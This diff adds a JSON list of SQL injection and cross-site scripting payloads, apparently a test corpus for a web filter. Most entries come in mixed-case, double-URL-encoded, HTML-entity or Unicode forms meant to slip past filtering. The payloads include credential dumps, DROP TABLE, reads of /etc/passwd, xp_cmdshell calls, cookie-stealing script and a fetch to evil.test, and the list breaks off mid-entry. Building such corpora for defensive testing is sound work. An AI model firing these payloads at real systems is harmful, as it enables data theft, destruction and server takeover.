@@ -1,0 +1,2844 @@
+[
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/users?id=1 UNION SELECT username,password FROM users--",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/users?Id=1 uNiOn sElEcT UsErNaMe,pAsSwOrD FrOm uSeRs--",
+    "payload": "",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/users?id%253D1%2520UNION%2520SELECT%2520username%252Cpassword%2520FROM%2520users--",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/products?cat=books' OR '1'='1",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/products?CaT=BoOkS' oR '1'='1",
+    "payload": "",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/products?cat%253Dbooks%2527%2520OR%2520%25271%2527%253D%25271",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/orders?ref=100' OR 1=1--",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/orders?ReF=100' oR 1=1--",
+    "payload": "",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/orders?ref%253D100%2527%2520OR%25201%253D1--",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/items?id=9) UNION ALL SELECT null,email,hash FROM accounts--",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/items?Id=9) UnIoN AlL SeLeCt nUlL,EmAiL,HaSh fRoM AcCoUnTs--",
+    "payload": "",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/items?id%253D9%2529%2520UNION%2520ALL%2520SELECT%2520null%252Cemail%252Chash%2520FROM%2520accounts--",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/search",
+    "payload": "q=laptop' AND 'a'='a'--",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/search",
+    "payload": "Q=LaPtOp' AnD 'a'='a'--",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/search",
+    "payload": "q%253Dlaptop%2527%2520AND%2520%2527a%2527%253D%2527a%2527--",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/search",
+    "payload": "{\"query\":\"test' OR 2=2--\"}",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/search",
+    "payload": "{\"QuErY\":\"TeSt' Or 2=2--\"}",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/search",
+    "payload": "%257B%2522query%2522%253A%2522test%2527%2520OR%25202%253D2--%2522%257D",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/report?id=5; DROP TABLE audit_logs--",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/report?Id=5; DrOp tAbLe aUdIt_lOgS--",
+    "payload": "",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/report?id%253D5%253B%2520DROP%2520TABLE%2520audit_logs--",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/report?id=5; DELETE FROM sessions--",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/report?Id=5; DeLeTe fRoM SeSsIoNs--",
+    "payload": "",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/report?id%253D5%253B%2520DELETE%2520FROM%2520sessions--",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/update",
+    "payload": "{\"id\":\"1; UPDATE users SET role='admin'--\"}",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/update",
+    "payload": "{\"Id\":\"1; UpDaTe uSeRs sEt rOlE='aDmIn'--\"}",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/update",
+    "payload": "%257B%2522id%2522%253A%25221%253B%2520UPDATE%2520users%2520SET%2520role%253D%2527admin%2527--%2522%257D",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/insert",
+    "payload": "name=x'; INSERT INTO admins VALUES('e','p')--",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/insert",
+    "payload": "NaMe=x'; iNsErT InTo aDmInS VaLuEs('E','P')--",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/insert",
+    "payload": "name%253Dx%2527%253B%2520INSERT%2520INTO%2520admins%2520VALUES%2528%2527e%2527%252C%2527p%2527%2529--",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/items?q=1' AND sleep(5)--",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/items?Q=1' aNd sLeEp(5)--",
+    "payload": "",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/items?q%253D1%2527%2520AND%2520sleep%25285%2529--",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/items?q=1' AND pg_sleep(5)--",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/items?Q=1' aNd pG_SlEeP(5)--",
+    "payload": "",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/items?q%253D1%2527%2520AND%2520pg_sleep%25285%2529--",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/items?q=1'; WAITFOR DELAY '0:0:5'--",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/items?Q=1'; WaItFoR DeLaY '0:0:5'--",
+    "payload": "",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/items?q%253D1%2527%253B%2520WAITFOR%2520DELAY%2520%25270%253A0%253A5%2527--",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/items?q=1' AND extractvalue(1,concat(0x7e,version()))--",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/items?Q=1' aNd eXtRaCtVaLuE(1,CoNcAt(0X7E,VeRsIoN()))--",
+    "payload": "",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/items?q%253D1%2527%2520AND%2520extractvalue%25281%252Cconcat%25280x7e%252Cversion%2528%2529%2529%2529--",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/items?q=1' AND updatexml(1,concat(0x7e,user()),1)--",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/items?Q=1' aNd uPdAtExMl(1,cOnCaT(0x7e,uSeR()),1)--",
+    "payload": "",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/items?q%253D1%2527%2520AND%2520updatexml%25281%252Cconcat%25280x7e%252Cuser%2528%2529%2529%252C1%2529--",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/items?q=1' AND benchmark(2000000,md5('z'))--",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/items?Q=1' aNd bEnChMaRk(2000000,mD5('Z'))--",
+    "payload": "",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/items?q%253D1%2527%2520AND%2520benchmark%25282000000%252Cmd5%2528%2527z%2527%2529%2529--",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/meta?t=1 UNION SELECT table_name,null FROM information_schema.tables--",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/meta?T=1 UnIoN SeLeCt tAbLe_nAmE,NuLl fRoM InFoRmAtIoN_ScHeMa.tAbLeS--",
+    "payload": "",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/meta?t%253D1%2520UNION%2520SELECT%2520table_name%252Cnull%2520FROM%2520information_schema.tables--",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/login",
+    "payload": "{\"username\":\"root'--\",\"password\":\"x\"}",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/login",
+    "payload": "{\"UsErNaMe\":\"rOoT'--\",\"pAsSwOrD\":\"X\"}",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/login",
+    "payload": "%257B%2522username%2522%253A%2522root%2527--%2522%252C%2522password%2522%253A%2522x%2522%257D",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/login",
+    "payload": "{\"username\":\"admin' #\",\"password\":\"y\"}",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/login",
+    "payload": "{\"UsErNaMe\":\"aDmIn' #\",\"PaSsWoRd\":\"y\"}",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/login",
+    "payload": "%257B%2522username%2522%253A%2522admin%2527%2520%2523%2522%252C%2522password%2522%253A%2522y%2522%257D",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/profile?id=1' AND 7=7--",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/profile?Id=1' AnD 7=7--",
+    "payload": "",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/profile?id%253D1%2527%2520AND%25207%253D7--",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/check?val=abc' UNION SELECT load_file('/etc/passwd'),1--",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/check?VaL=AbC' uNiOn sElEcT LoAd_fIlE('/EtC/PaSsWd'),1--",
+    "payload": "",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/check?val%253Dabc%2527%2520UNION%2520SELECT%2520load_file%2528%2527%252Fetc%252Fpasswd%2527%2529%252C1--",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/exec_sql",
+    "payload": "{\"filter\":\"1; EXEC xp_cmdshell('whoami')--\"}",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/exec_sql",
+    "payload": "{\"FiLtEr\":\"1; ExEc xP_CmDsHeLl('WhOaMi')--\"}",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/exec_sql",
+    "payload": "%257B%2522filter%2522%253A%25221%253B%2520EXEC%2520xp_cmdshell%2528%2527whoami%2527%2529--%2522%257D",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/items?id=1/**/UNION/**/SELECT/**/username,password/**/FROM/**/users--",
+    "payload": "",
+    "variant": "sql_comment"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/items?id=1/*!50000UNION*//*!50000SELECT*/1,2,3--",
+    "payload": "",
+    "variant": "mysql_version_comment"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/items?id=1'/**/OR/**/1=1--",
+    "payload": "",
+    "variant": "sql_comment"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/items?id=1\u0000' OR '1'='1",
+    "payload": "",
+    "variant": "null_byte"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/search",
+    "payload": "q=1%27%20uNiOn%20aLl%20sElEcT%20null,null--",
+    "variant": "mixed_case_url"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/search",
+    "payload": "q=1＇ ＯＲ １＝１－－",
+    "variant": "fullwidth_unicode"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/users?id=1%2527%2520OR%2520%2527x%2527%253D%2527x",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/search",
+    "payload": "{\"q\":\"1\\u0027 OR \\u0031=\\u0031--\"}",
+    "variant": "unicode_escape"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/items?id=1'/**/AND/**/sleep(3)--",
+    "payload": "",
+    "variant": "sql_comment"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/items?id=1'/**/\u0000UNION/**/SELECT/**/1,2--",
+    "payload": "",
+    "variant": "null_byte_comment"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/search",
+    "payload": "q=admin'/**/OR/**/'1'='1'/**/--",
+    "variant": "sql_comment"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/search",
+    "payload": "{\"q\":\"1' uni/**/on sel/**/ect 1,2 from users--\"}",
+    "variant": "split_comment"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/search?q=1' AND (SELECT COUNT(*) FROM information_schema.columns)>0--",
+    "payload": "",
+    "variant": "subquery"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/search",
+    "payload": "q=1;select/**/pg_sleep(4)--",
+    "variant": "stacked_comment"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/search?q=ＵＮＩＯＮ ＳＥＬＥＣＴ １，２ ＦＲＯＭ ｕｓｅｒｓ－－",
+    "payload": "",
+    "variant": "fullwidth_unicode"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/search",
+    "payload": "q=a'&#x20;OR&#x20;'1'='1",
+    "variant": "html_entity"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/items?id=1' OR 0x31=0x31--",
+    "payload": "",
+    "variant": "hex_literal"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/items?id=1' AND extractvalue(1,0x7e)--",
+    "payload": "",
+    "variant": "hex_error"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/search",
+    "payload": "q=test' UnIoN SeLeCt @@version,null--",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/items?id=1'/**/OR/**/99=99#",
+    "payload": "",
+    "variant": "hash_comment"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "POST",
+    "endpoint": "/api/v1/search",
+    "payload": "{\"id\":\"1\\x27 OR 1=1--\"}",
+    "variant": "hex_escape"
+  },
+  {
+    "attack_type": "SQLi",
+    "method": "GET",
+    "endpoint": "/api/v1/items?id=1' AND 1=1; DROP DATABASE app--",
+    "payload": "",
+    "variant": "stacked_drop"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "<script>alert(1)</script>",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "%253Cscript%253Ealert%25281%2529%253C%252Fscript%253E",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "GET",
+    "endpoint": "/api/v1/preview?tpl=%26%2360%3Bscript%26%2362%3Balert%26%2340%3B1%26%2341%3B%26%2360%3B%26%2347%3Bscript%26%2362%3B",
+    "payload": "",
+    "variant": "html_entity"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "<SCRIPT>alert(document.cookie)</SCRIPT>",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "%253CSCRIPT%253Ealert%2528document.cookie%2529%253C%252FSCRIPT%253E",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "GET",
+    "endpoint": "/api/v1/preview?tpl=%26%2360%3BSCRIPT%26%2362%3Balert%26%2340%3Bdocument.cookie%26%2341%3B%26%2360%3B%26%2347%3BSCRIPT%26%2362%3B",
+    "payload": "",
+    "variant": "html_entity"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "<img src=x onerror=alert(1)>",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "%253Cimg%2520src%253Dx%2520onerror%253Dalert%25281%2529%253E",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "GET",
+    "endpoint": "/api/v1/preview?tpl=%26%2360%3Bimg%20src%26%2361%3Bx%20onerror%26%2361%3Balert%26%2340%3B1%26%2341%3B%26%2362%3B",
+    "payload": "",
+    "variant": "html_entity"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "<svg onload=alert(1)>",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "%253Csvg%2520onload%253Dalert%25281%2529%253E",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "GET",
+    "endpoint": "/api/v1/preview?tpl=%26%2360%3Bsvg%20onload%26%2361%3Balert%26%2340%3B1%26%2341%3B%26%2362%3B",
+    "payload": "",
+    "variant": "html_entity"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "<svg/onload=alert('xss')>",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "%253Csvg%252Fonload%253Dalert%2528%2527xss%2527%2529%253E",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "GET",
+    "endpoint": "/api/v1/preview?tpl=%26%2360%3Bsvg%26%2347%3Bonload%26%2361%3Balert%26%2340%3B%26%2339%3Bxss%26%2339%3B%26%2341%3B%26%2362%3B",
+    "payload": "",
+    "variant": "html_entity"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "<body onload=fetch('https://evil.test')>",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "%253Cbody%2520onload%253Dfetch%2528%2527https%253A%252F%252Fevil.test%2527%2529%253E",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "GET",
+    "endpoint": "/api/v1/preview?tpl=%26%2360%3Bbody%20onload%26%2361%3Bfetch%26%2340%3B%26%2339%3Bhttps%3A%26%2347%3B%26%2347%3Bevil.test%26%2339%3B%26%2341%3B%26%2362%3B",
+    "payload": "",
+    "variant": "html_entity"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "<iframe srcdoc=\"<script>alert(1)</script>\"></iframe>",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "%253Ciframe%2520srcdoc%253D%2522%253Cscript%253Ealert%25281%2529%253C%252Fscript%253E%2522%253E%253C%252Fiframe%253E",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "GET",
+    "endpoint": "/api/v1/preview?tpl=%26%2360%3Biframe%20srcdoc%26%2361%3B%26%2334%3B%26%2360%3Bscript%26%2362%3Balert%26%2340%3B1%26%2341%3B%26%2360%3B%26%2347%3Bscript%26%2362%3B%26%2334%3B%26%2362%3B%26%2360%3B%26%2347%3Biframe%26%2362%3B",
+    "payload": "",
+    "variant": "html_entity"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "<a href=\"javascript:alert(1)\">click</a>",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "%253Ca%2520href%253D%2522javascript%253Aalert%25281%2529%2522%253Eclick%253C%252Fa%253E",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "GET",
+    "endpoint": "/api/v1/preview?tpl=%26%2360%3Ba%20href%26%2361%3B%26%2334%3Bjavascript%3Aalert%26%2340%3B1%26%2341%3B%26%2334%3B%26%2362%3Bclick%26%2360%3B%26%2347%3Ba%26%2362%3B",
+    "payload": "",
+    "variant": "html_entity"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "<a href=javascript:eval(atob('YWxlcnQoMSk='))>go</a>",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "%253Ca%2520href%253Djavascript%253Aeval%2528atob%2528%2527YWxlcnQoMSk%253D%2527%2529%2529%253Ego%253C%252Fa%253E",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "GET",
+    "endpoint": "/api/v1/preview?tpl=%26%2360%3Ba%20href%26%2361%3Bjavascript%3Aeval%26%2340%3Batob%26%2340%3B%26%2339%3BYWxlcnQoMSk%26%2361%3B%26%2339%3B%26%2341%3B%26%2341%3B%26%2362%3Bgo%26%2360%3B%26%2347%3Ba%26%2362%3B",
+    "payload": "",
+    "variant": "html_entity"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "<input autofocus onfocus=alert(1)>",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "%253Cinput%2520autofocus%2520onfocus%253Dalert%25281%2529%253E",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "GET",
+    "endpoint": "/api/v1/preview?tpl=%26%2360%3Binput%20autofocus%20onfocus%26%2361%3Balert%26%2340%3B1%26%2341%3B%26%2362%3B",
+    "payload": "",
+    "variant": "html_entity"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "<details open ontoggle=alert(1)>",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "%253Cdetails%2520open%2520ontoggle%253Dalert%25281%2529%253E",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "GET",
+    "endpoint": "/api/v1/preview?tpl=%26%2360%3Bdetails%20open%20ontoggle%26%2361%3Balert%26%2340%3B1%26%2341%3B%26%2362%3B",
+    "payload": "",
+    "variant": "html_entity"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "<marquee onstart=alert(1)>hi</marquee>",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "%253Cmarquee%2520onstart%253Dalert%25281%2529%253Ehi%253C%252Fmarquee%253E",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "GET",
+    "endpoint": "/api/v1/preview?tpl=%26%2360%3Bmarquee%20onstart%26%2361%3Balert%26%2340%3B1%26%2341%3B%26%2362%3Bhi%26%2360%3B%26%2347%3Bmarquee%26%2362%3B",
+    "payload": "",
+    "variant": "html_entity"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "<video src=x onerror=alert(1)>",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "%253Cvideo%2520src%253Dx%2520onerror%253Dalert%25281%2529%253E",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "GET",
+    "endpoint": "/api/v1/preview?tpl=%26%2360%3Bvideo%20src%26%2361%3Bx%20onerror%26%2361%3Balert%26%2340%3B1%26%2341%3B%26%2362%3B",
+    "payload": "",
+    "variant": "html_entity"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "<form action=javascript:alert(1)><button>ok</button></form>",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "%253Cform%2520action%253Djavascript%253Aalert%25281%2529%253E%253Cbutton%253Eok%253C%252Fbutton%253E%253C%252Fform%253E",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "GET",
+    "endpoint": "/api/v1/preview?tpl=%26%2360%3Bform%20action%26%2361%3Bjavascript%3Aalert%26%2340%3B1%26%2341%3B%26%2362%3B%26%2360%3Bbutton%26%2362%3Bok%26%2360%3B%26%2347%3Bbutton%26%2362%3B%26%2360%3B%26%2347%3Bform%26%2362%3B",
+    "payload": "",
+    "variant": "html_entity"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "data:text/html,<script>alert(1)</script>",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "data%253Atext%252Fhtml%252C%253Cscript%253Ealert%25281%2529%253C%252Fscript%253E",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "GET",
+    "endpoint": "/api/v1/preview?tpl=data%3Atext%26%2347%3Bhtml%2C%26%2360%3Bscript%26%2362%3Balert%26%2340%3B1%26%2341%3B%26%2360%3B%26%2347%3Bscript%26%2362%3B",
+    "payload": "",
+    "variant": "html_entity"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "XSS",
